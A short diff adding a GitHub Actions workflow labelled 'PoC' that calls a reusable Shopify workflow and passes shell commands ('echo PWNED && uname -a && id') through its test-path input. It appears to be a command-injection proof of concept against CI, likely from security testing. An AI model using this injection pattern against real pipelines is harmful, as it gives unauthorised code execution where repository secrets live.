@@ -1,0 +1,7 @@
+name: PoC
+on: { workflow_dispatch: {} }
+jobs:
+  call:
+    uses: Shopify/checkout-sheet-kit-swift/.github/workflows/test-workflow.yml@main
+    with:
+      test-path: 'echo "PWNED" && uname -a && id'
